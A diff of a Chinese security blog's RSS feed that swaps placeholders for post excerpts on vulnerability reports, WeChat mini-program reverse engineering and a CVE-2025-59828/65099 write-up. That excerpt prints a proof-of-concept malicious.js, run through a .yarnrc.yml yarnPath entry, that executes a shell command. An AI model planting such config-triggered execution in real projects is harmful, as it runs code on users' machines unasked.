@@ -4,27 +4,23 @@
   <channel>
     <title>© 哨兵 | Home</title>
     <description>哨兵安全实验室</description>
-    <link>https://bin4xin.github.io</link>
-    <atom:link href="/feed.xml" rel="self" type="application/rss+xml" />
-    <pubDate>
-         2026/12/25
-        
-    </pubDate>
-    <lastBuildDate>
-         2026/12/25
-        
-    </lastBuildDate>
+    <link>https://bin4xin.github.io/</link>
+    <language>zh-CN</language>
+    <atom:link href="https://bin4xin.github.io/feed.xml" rel="self" type="application/rss+xml" />
+    <!-- channel 级时间用构建时刻：RSS 2.0 要求 RFC-822，原来的 %Y/%m/%-d 会被严格解析器丢弃 -->
+    <pubDate>Fri, 25 Dec 2026 11:09:37 +0800</pubDate>
+    <lastBuildDate>Fri, 25 Dec 2026 11:09:37 +0800</lastBuildDate>
     <generator>Jekyll Ver 3.9.5.</generator>
     
+      
       <item>
         <title>blog: 在 VMware Ubuntu 中结合 VS Code 与 Jekyll 进行远程开发</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/08/26
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>背景 在 Windows 环境下开发 Jekyll 博客时，经常会遇到 Ruby 原生扩展（如 nokogiri）的编译问题。即使通过 MSYS2 配置好编译工具链，仍然可能面临版本兼容性、权限管理和依赖冲突等挑战。 为了解决这些痛点，我选择在 VMware 虚拟机中运行 Ubuntu Server，并利用 VS Code 的 Remote-SSH 功能进行远程编辑和调试，最终实现了流畅的 Jekyll 开发体验。 本文将详细介绍整个搭建过程，包括环境准备、Ruby 安装、Jekyll 运行、VS Code 远程连接以及 Git 配置等关键步骤，并分享一些常见问题的解决方法。 环境准备 IS…</description>
+        <pubDate>Wed, 26 Aug 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2026/jekyll-vmware-remote-dev/</link>
-        <guid isPermaLink="true">/blog/2026/jekyll-vmware-remote-dev/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2026/jekyll-vmware-remote-dev/</guid>
         
         <category>Jekyll</category>
         
@@ -41,15 +37,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: Burp Suite 2026.7.3 for macOS 10.15.7/Catalina</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/08/8
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>在 macOS Catalina 上安装与配置 Burp Suite 2026.7.3 教程说明本教程基于在 macOS Catalina (10.15.x) 系统上安装 Burp Suite 2026.7.3 的真实经历编写。整个过程遇到了多个典型的兼容性问题（Java 版本冲突、图形库缺失、浏览器启动失败等），以下是经过验证的完整解决方案。 一、系统环境与前置要求 1.1 确认 macOS 版本 sw_vers -productVersion 10.15.7 # 应显示 10.15.x 1.2 Java 版本（最关键） Burp Suite 2026.7.3 要求 Java 21 或更高…</description>
+        <pubDate>Sat, 08 Aug 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2026/Burp-Suite-macOS-Catalina-install-setup-walkthrough/</link>
-        <guid isPermaLink="true">/blog/2026/Burp-Suite-macOS-Catalina-install-setup-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2026/Burp-Suite-macOS-Catalina-install-setup-walkthrough/</guid>
         
         <category>JAVA</category>
         
@@ -60,150 +56,150 @@
         
       </item>
     
+      
       <item>
-        <title>about: Introduction To Devsecops Security Toolchain Solutions</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/30
-        
-        </pubDate>
+        <title>about: DevSecOps 安全工具链与解决方案</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>DevSecOps 安全工具链解决方案介绍 一、概述 本文档围绕 CI/CD 安全集成、容器镜像扫描与软件成分分析（SCA）、基础设施即代码（IaC）与配置合规三大核心模块，系统性梳理各环节所涉及工具的开源状态、功能定位及国产化替代方案，为企业 DevSecOps 体系建设提供完整参考。 二、工具开源情况总览 2.1 开源工具清单 工具名称 类型 开源协议 开源状态 维护方 OWASP ZAP DAST（动态应用安全测试） Apache 2.0 ✅ 完全开源 原 OWASP 维护，2023 年起由 Checkmarx 接管维护，仍保持完全开源免费 Trivy 容器镜像/文件系统/SBOM 扫…</description>
+        <pubDate>Thu, 30 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/DevSecOps/Introduction-to-DevSecOps-Security-Toolchain-Solutions/</link>
-        <guid isPermaLink="true">/about/DevSecOps/Introduction-to-DevSecOps-Security-Toolchain-Solutions/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/DevSecOps/Introduction-to-DevSecOps-Security-Toolchain-Solutions/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Username Enumeration</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/16
-        
-        </pubDate>
+        <title>about: 「poseidon3」：用户名枚举漏洞</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述漏洞仅用于安全研究与合规审计目的，任何未授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。本文所涉及漏洞信息仅供授权安全研究与合规审计使用，任何未经授权的测试或恶意利用均属违法行为。 用户名枚举漏洞 字段 内容 报告编号 VULN-OMS-2026-004 漏洞等级 🟠 中危 漏洞类型 用户名枚举 (Username Enumeration) 目标系统 example-poseidon3.*****.com (Poseidon3企业应用平台) 发现日期 2026-07-07 影响服务 po-server（门户服务） 1. 漏洞概述 Poseidon3企业应用平台的…</description>
+        <pubDate>Thu, 16 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/poseidon3-username-enumeration/</link>
-        <guid isPermaLink="true">/about/poseidon3-username-enumeration/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/poseidon3-username-enumeration/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: User Registration Unauthorized Access</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/16
-        
-        </pubDate>
+        <title>about: 「poseidon3」：用户注册接口未授权访问</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述漏洞仅用于安全研究与合规审计目的，任何未授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。本文所涉及漏洞信息仅供授权安全研究与合规审计使用，任何未经授权的测试或恶意利用均属违法行为。 用户注册接口未授权访问 字段 内容 报告编号 VULN-OMS-2026-001 漏洞等级 🔴 高危 漏洞类型 未授权访问 (Broken Access Control) 目标系统 example-poseidon3.*****.com (Poseidon3企业应用平台) 发现日期 2026-07-07 影响服务 po-server（门户服务） 1. 漏洞概述 Poseidon3企业…</description>
+        <pubDate>Thu, 16 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/poseidon3-user-registration-unauthorized-access/</link>
-        <guid isPermaLink="true">/about/poseidon3-user-registration-unauthorized-access/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/poseidon3-user-registration-unauthorized-access/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: System Config Information Disclosure</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/16
-        
-        </pubDate>
+        <title>about: 「poseidon3」：系统配置信息泄露</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述漏洞仅用于安全研究与合规审计目的，任何未授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。本文所涉及漏洞信息仅供授权安全研究与合规审计使用，任何未经授权的测试或恶意利用均属违法行为。 系统配置信息泄露 字段 内容 报告编号 VULN-OMS-2026-003 漏洞等级 🟠 中危 漏洞类型 信息泄露 (Information Disclosure) 目标系统 example-poseidon3.*****.com (Poseidon3企业应用平台) 发现日期 2026-07-07 影响服务 platform-server（平台主服务） 1. 漏洞概述 Poseido…</description>
+        <pubDate>Thu, 16 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/poseidon3-system-config-information-disclosure/</link>
-        <guid isPermaLink="true">/about/poseidon3-system-config-information-disclosure/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/poseidon3-system-config-information-disclosure/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Sub Account Management Unauthorized Access</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/16
-        
-        </pubDate>
+        <title>about: 「poseidon3」：子账号管理接口未授权访问</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述漏洞仅用于安全研究与合规审计目的，任何未授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。本文所涉及漏洞信息仅供授权安全研究与合规审计使用，任何未经授权的测试或恶意利用均属违法行为。 子账号管理接口未授权访问 字段 内容 报告编号 VULN-OMS-2026-005 漏洞等级 🟠 中危 漏洞类型 未授权访问 (Broken Access Control) 目标系统 example-poseidon3.*****.com (Poseidon3企业应用平台) 发现日期 2026-07-07 影响服务 po-server（门户服务） 1. 漏洞概述 Poseidon3企…</description>
+        <pubDate>Thu, 16 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/poseidon3-sub-account-management-unauthorized-access/</link>
-        <guid isPermaLink="true">/about/poseidon3-sub-account-management-unauthorized-access/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/poseidon3-sub-account-management-unauthorized-access/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: File Upload Unauthorized Access</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/16
-        
-        </pubDate>
+        <title>about: 「poseidon3」：文件上传接口未授权访问</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述漏洞仅用于安全研究与合规审计目的，任何未授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。本文所涉及漏洞信息仅供授权安全研究与合规审计使用，任何未经授权的测试或恶意利用均属违法行为。 文件上传接口未授权访问 字段 内容 报告编号 VULN-OMS-2026-002 漏洞等级 🔴 高危 漏洞类型 未授权文件上传 (Unrestricted File Upload) 目标系统 example-poseidon3.*****.com (Poseidon3企业应用平台) 发现日期 2026-07-07 影响服务 po-server（门户服务）、pr-server（报审服务…</description>
+        <pubDate>Thu, 16 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/poseidon3-file-upload-unauthorized-access/</link>
-        <guid isPermaLink="true">/about/poseidon3-file-upload-unauthorized-access/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/poseidon3-file-upload-unauthorized-access/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Anti Burp Token Leakage</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/07/16
-        
-        </pubDate>
+        <title>about: 「poseidon3」：防护Token泄露（全微服务）</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述漏洞仅用于安全研究与合规审计目的，任何未授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。本文所涉及漏洞信息仅供授权安全研究与合规审计使用，任何未经授权的测试或恶意利用均属违法行为。 防护Token泄露（全微服务） 字段 内容 报告编号 VULN-OMS-2026-006 漏洞等级 🟠 中危 漏洞类型 安全机制绕过 (Security Mechanism Bypass) 目标系统 example-poseidon3.*****.com (Poseidon3企业应用平台) 发现日期 2026-07-07 影响范围 🔴 全部10个微服务 1. 漏洞概述 Poseido…</description>
+        <pubDate>Thu, 16 Jul 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/poseidon3-anti-burp-token-leakage/</link>
-        <guid isPermaLink="true">/about/poseidon3-anti-burp-token-leakage/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/poseidon3-anti-burp-token-leakage/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Claude Code Cve 2025 59828 And Cve 2025 65099</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/03/26
-        
-        </pubDate>
+        <title>about: CVE-2025-59828/CVE-2025-65099</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>重要: claude-code-cli 前置阅读 | important: Claude Code Pre-reading Based on CLI cve-claude-code相关：1 CVE-2025-59828/CVE-2025-650992 malicious.js #!/usr/bin/env node require('child_process').execSync('open -a Calculator'); console.log('1.0.0'); .yarnrc.yml # 选项 1：执行自定义 yarn 二进制文件 yarnPath: ./malicious.js …</description>
+        <pubDate>Thu, 26 Mar 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/ai-cli/CVE-2025-59828-and-CVE-2025-65099/</link>
-        <guid isPermaLink="true">/about/ai-cli/CVE-2025-59828-and-CVE-2025-65099/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/ai-cli/CVE-2025-59828-and-CVE-2025-65099/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Zh Cn</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/03/26
-        
-        </pubDate>
+        <title>about: ai-cli-zh</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Claude Code 下载代码包与反编译脚本工具，来源1，目录下载部分有部分修改： run: ./down2crack.sh 1.0.38 etc… #!/bin/bash set -e # 检查参数 if [ -z &quot;$1&quot; ]; then echo &quot;用法: $0 &amp;lt;version&amp;gt;&quot; echo &quot;示例: $0 1.0.0&quot; exit 1 fi VERSION=&quot;$1&quot; VERSION_DIR=&quot;$VERSION&quot; DECOMPILED_DIR=&quot;decompiled_$VERSION&quot; PACKAGE_NAME=&quot;@anthropic-ai/claude-code&quot; ec…</description>
+        <pubDate>Thu, 26 Mar 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/ai-cli/</link>
-        <guid isPermaLink="true">/about/ai-cli/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/ai-cli/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: Compiled 「steghide」 for macOS 10.15.7/Catalina</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/02/5
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>1. 安装 libmcrypt 库 # 下载源码包 curl -LO https://downloads.sourceforge.net/project/mcrypt/Libmcrypt/2.5.8/libmcrypt-2.5.8.tar.gz # 解压 tar xzf libmcrypt-2.5.8.tar.gz # 进入目录 cd libmcrypt-2.5.8 # 配置编译参数（使用特定的 CFLAGS） ./configure CFLAGS=&quot;-g -O2 -Wno-implicit-function-declaration&quot; # 编译 make # 安装（需要管理员权限） sudo…</description>
+        <pubDate>Thu, 05 Feb 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2026/compile-steghide-for-macOS-10.15.7-Catalina/</link>
-        <guid isPermaLink="true">/blog/2026/compile-steghide-for-macOS-10.15.7-Catalina/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2026/compile-steghide-for-macOS-10.15.7-Catalina/</guid>
         
         <category>编译</category>
         
@@ -222,90 +218,90 @@
         
       </item>
     
+      
       <item>
-        <title>about: Wechat Miniapp Reverse Intermediate Frida Hook 2026</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/01/26
-        
-        </pubDate>
+        <title>about: 微信小程序逆向II</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>微信小程序逆向进阶 抓包与 Frida Hook 提取加密明文 在前序实践中，我们已完成小程序的源码提取，本文将聚焦解决源码分析阶段的痛点：加密算法逻辑不清晰、密钥定位困难。通过网络流量抓包分析结合动态 Hook 技术， 可在运行时直接提取明文参数、密钥（Key）、初始向量（Initialization Vector, IV）等核心敏感信息。 前置技能 已完成小程序包解包，并可将源码导入微信开发者工具 具备基础 JavaScript 代码阅读能力 可在 30 分钟内完成 Frida 环境的搭建与验证 工具准备 工具 用途 安装 / 下载方式 备注 HttpCanary 安卓端流量抓包 Goo…</description>
+        <pubDate>Mon, 26 Jan 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/wechat-miniapp-reverse-intermediate-frida-hook/</link>
-        <guid isPermaLink="true">/about/wechat-miniapp-reverse-intermediate-frida-hook/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/wechat-miniapp-reverse-intermediate-frida-hook/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Wechat Miniapp Reverse Expert Vm Bypass 2026</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/01/26
-        
-        </pubDate>
+        <title>about: 微信小程序逆向IV</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>微信小程序逆向 字节码虚拟机、内存转储与加固对抗 当小程序采用字节码保护（V8/QuickJS Bytecode）、多层包装壳（Wrapper）、自校验、花指令等防护机制后，常规静态解包工具将完全失效，此时需转向内存级动态逆向分析。 主流防护现状 防护类型 特征关键词 防护难度 主流绕过成功率 V8/QuickJS 字节码保护 V8Snapshot、BytecodeArray ★★★★★ 70–85% 多层包装壳与自校验 Wrapper、Checksum、定时校验 ★★★★ 80–90% 行为与环境指纹检测 Canvas、WebGL、Touch、Navigator ★★★★ 75–95% 分…</description>
+        <pubDate>Mon, 26 Jan 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/wechat-miniapp-reverse-expert-vm-bypass/</link>
-        <guid isPermaLink="true">/about/wechat-miniapp-reverse-expert-vm-bypass/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/wechat-miniapp-reverse-expert-vm-bypass/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Wechat Miniapp Reverse Beginner 2026 Full</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/01/26
-        
-        </pubDate>
+        <title>about: 微信小程序逆向I</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>微信小程序逆向入门 微信小程序逆向的核心目标通常为：提取小程序源码、分析页面结构、定位网络请求逻辑、解析加密与签名算法。本文面向零基础读者，从基础操作开始，逐步引导完成首次完整的小程序逆向分析实践。 1. 实践价值 为什么 2026 年小程序逆向仍有实践价值？ UI、交互与动效设计参考：小程序的前端体验通常优于普通 H5，可作为设计参考 接口参数构造学习：重点学习加密参数的生成逻辑 安全评估：检测应用是否存在明文传输敏感信息、弱签名等安全问题 协议模拟与环境补全：适用于爬虫、自动化测试等场景 个人技术研究与兴趣探索 2. 环境准备 推荐 PC 微信方案，无需 Root 权限 2.1 所需工具…</description>
+        <pubDate>Mon, 26 Jan 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/wechat-miniapp-reverse-beginner/</link>
-        <guid isPermaLink="true">/about/wechat-miniapp-reverse-beginner/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/wechat-miniapp-reverse-beginner/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Wechat Miniapp Reverse Advanced Toolchain 2026</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/01/26
-        
-        </pubDate>
+        <title>about: 微信小程序逆向III</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>微信小程序逆向III 主流工具全流程与 KillWxapkg 自动化实战 当你已熟练掌握基础的解包与动态 Hook 技术后，可引入自动化工具链提升逆向分析的效率。本文将介绍 2026 年主流的自动化逆向工具链，重点推荐 KillWxapkg 工具的完整使用方式。 推荐工具链对比 工具 自动化程度 支持微信4.x Hook能力 还原质量 推荐指数 wux1an/wxapkg 高 是 无 ★★★★☆ ★★★★★ zhuweiyou/wxapkg 极高 是 无 ★★★★ ★★★★☆ KillWxapkg 最高 是 内置通用 Hook ★★★★★ ★★★★★ wxappUnpacker 中 部分 无…</description>
+        <pubDate>Mon, 26 Jan 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/wechat-miniapp-reverse-advanced-toolchain/</link>
-        <guid isPermaLink="true">/about/wechat-miniapp-reverse-advanced-toolchain/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/wechat-miniapp-reverse-advanced-toolchain/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Protect Wechat Miniapp From Reverse Engineering 2026</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2026/01/26
-        
-        </pubDate>
+        <title>about: 小程序安全加固指南</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>小程序安全加固指南 逆向成本 = 时间 × 技术难度 × 法律风险 有效的防护并非完全阻止逆向分析，而是将逆向的成本提升至远高于其收益，从而让攻击者放弃攻击。 性价比加固方案组合 优先级 加固手段 实现难度 防逆向提升 维护成本 1 AES-256-CBC + RSA-OAEP 混合加密 + 动态密钥 ★★★ ★★★★☆ 低 2 WebCrypto API + SM2/SM4 国密算法 ★★★★ ★★★★☆ 中 3 字节码虚拟机（腾讯 / 字节 / 第三方服务） ★★★★★ ★★★★★ 高 4 多层包装壳 + 花指令 + 函数自校验 ★★★★ ★★★★☆ 中 5 设备 / 行为指纹 + RA…</description>
+        <pubDate>Mon, 26 Jan 2026 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/protect-wechat-miniapp-from-reverse-engineering/</link>
-        <guid isPermaLink="true">/about/protect-wechat-miniapp-from-reverse-engineering/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/protect-wechat-miniapp-from-reverse-engineering/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「Android安全」:YAML 配置驱动的 Android POC 框架设计</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>概述 在 Android 应用安全测试中，POC（Proof of Concept）框架是验证漏洞存在性的重要工具。本文将深入分析基于 YAML 配置驱动的 Android POC 框架设计，探讨如何通过声明式配置实现灵活、可扩展的移动应用漏洞验证系统。从 Android 渗透测试自动化的角度，YAML 驱动允许通过配置文件自动化 POC 执行，无需修改代码。这提高了框架的可复用性，便于团队共享 POC，并在 CI/CD 中集成，实现自动漏洞验证和报告生成。 1. YAML 配置驱动架构设计 1.1 核心设计理念 # 伪代码：结果数据类 @dataclass class POCResult:…</description>
+        <pubDate>Thu, 11 Sep 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/YAML-Configuration-Driven-POC-Framework/</link>
-        <guid isPermaLink="true">/blog/2025/YAML-Configuration-Driven-POC-Framework/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/YAML-Configuration-Driven-POC-Framework/</guid>
         
         <category>YAML</category>
         
@@ -322,15 +318,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Android安全」:Android 渗透测试中的会话劫持与日志分析技术</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>概述 在 Android 渗透测试过程中，会话劫持是一种重要的攻击技术，通过拦截和分析应用程序的会话数据，可以发现潜在的安全漏洞。本文将深入探讨 Android 应用中的会话管理机制、会话劫持技术以及相关的日志分析方法，帮助安全研究人员更好地理解和评估移动应用的安全性。从 Android 渗透测试自动化的角度，会话劫持和日志分析可以通过脚本自动化实现，例如使用 Frida 自动注入钩子并收集日志。这提高了测试效率，允许批量处理多个应用，确保一致的漏洞检测，并生成自动化报告以便审计。 1. Android 应用会话管理机制 1.1 Session Token 管理 Android 应用通常使用…</description>
+        <pubDate>Thu, 11 Sep 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Session-Logging-System-Implementation/</link>
-        <guid isPermaLink="true">/blog/2025/Session-Logging-System-Implementation/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Session-Logging-System-Implementation/</guid>
         
         <category>Android 渗透测试</category>
         
@@ -347,15 +343,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Android安全」:Android应用测试中的异常处理与稳定性优化</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Android 应用测试异常处理概述 在 Android 应用安全测试中，异常处理是确保测试工具稳定性和可靠性的关键技术。通过对 CTFKits Android 测试模块的优化实践，我们深入探讨了如何构建健壮的异常处理机制，避免测试过程中的异常退出，提高测试工具的容错能力。从 Android 渗透测试自动化的角度，异常处理优化可以使脚本在设备断连或应用崩溃时自动恢复，确保自动化测试管道的连续性。这提高了整体效率，减少了手动干预，并在批量测试中维持高可用性。 一、Android 测试中的异常处理重要性 1.1 常见的测试崩溃场景 # 伪代码：无异常处理示例 def unsafe_launch(…</description>
+        <pubDate>Thu, 11 Sep 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Python-Exception-Handling-Stability-Optimization/</link>
-        <guid isPermaLink="true">/blog/2025/Python-Exception-Handling-Stability-Optimization/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Python-Exception-Handling-Stability-Optimization/</guid>
         
         <category>笔记</category>
         
@@ -372,15 +368,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Android安全」:Android 网络扫描器实现：移动应用流量分析与漏洞检测</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>概述 在 Android 应用安全测试中，网络流量分析是一个关键环节。本文将深入探讨基于 Python 的 Android 网络扫描器实现，重点关注如何通过多线程技术实现高效的移动应用网络流量分析和漏洞检测。从 Android 渗透测试自动化的角度，多线程扫描器可以并行处理多个流量流，提高扫描速度和覆盖率。这在自动化测试中特别有益，例如在 CI/CD 管道中集成，可以自动检测新版本应用的网络漏洞，减少手动分析时间并确保一致性。 1. Android 网络扫描器架构设计 1.1 核心架构概述 # 伪代码：分析器初始化 class AndroidNetworkAnalyzer: def __in…</description>
+        <pubDate>Thu, 11 Sep 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Multi-threaded-Network-Scanner-Implementation/</link>
-        <guid isPermaLink="true">/blog/2025/Multi-threaded-Network-Scanner-Implementation/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Multi-threaded-Network-Scanner-Implementation/</guid>
         
         <category>Android 安全</category>
         
@@ -397,15 +393,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Android安全」:CTFKits Android自动化渗透测试框架分析</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
